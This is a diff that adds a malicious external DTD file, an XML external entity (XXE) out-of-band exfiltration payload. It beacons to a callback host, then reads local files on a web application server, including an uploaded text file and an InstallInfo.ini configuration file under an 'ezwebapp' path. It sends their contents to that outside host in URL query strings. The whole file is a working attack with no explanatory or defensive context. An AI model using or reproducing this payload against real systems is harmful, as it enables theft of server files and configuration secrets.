@@ -1,0 +1,14 @@
+<!ENTITY % b SYSTEM "http://s294.callback.red/i028-t2-ct-beacon-8f4a2c">
+%b;
+<!ENTITY % empty "">
+<!ENTITY % e_empty "<!ENTITY &#x25; x_empty SYSTEM 'http://s294.callback.red/i028-t2-ct-empty-8f4a2c?d=%empty;'>">
+%e_empty;
+%x_empty;
+<!ENTITY % pos SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/upload/webplatform/interaction/1797591829588.txt">
+<!ENTITY % e_pos "<!ENTITY &#x25; x_pos SYSTEM 'http://s294.callback.red/i028-t2-ct-pos-8f4a2c?d=%pos;'>">
+%e_pos;
+%x_pos;
+<!ENTITY % instinfo SYSTEM "file:///D:/ezwebapp/webapps/CommonService/WEB-INF/lib/Config/InstallInfo.ini">
+<!ENTITY % e_instinfo "<!ENTITY &#x25; x_instinfo SYSTEM 'http://s294.callback.red/i028-t2-ct-installinfo-8f4a2c?d=%instinfo;'>">
+%e_instinfo;
+%x_instinfo;
